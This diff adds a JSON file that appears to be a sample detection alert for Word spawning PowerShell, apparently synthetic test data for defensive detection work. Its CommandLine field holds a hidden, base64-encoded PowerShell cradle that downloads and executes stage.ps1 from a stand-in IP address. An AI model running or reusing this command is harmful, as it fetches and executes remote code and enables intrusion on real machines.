@@ -1,0 +1,17 @@
+{
+  "rule": {
+    "name": "Office Application Spawned PowerShell"
+  },
+  "@timestamp": "2026-01-15T09:41:07Z",
+  "host": {
+    "name": "WS-0142"
+  },
+  "user": {
+    "name": "jdoe"
+  },
+  "EventID": 1,
+  "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+  "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+  "CommandLine": "powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwAvAHMAdABhAGcAZQAuAHAAcwAxACcAKQA=",
+  "Hashes": "SHA256=3f9a1c07b2d84e653f9a1c07b2d84e653f9a1c07b2d84e653f9a1c07b2d84e65,IMPHASH=7c3e91a5d0b2468f7c3e91a5d0b2468f"
+}
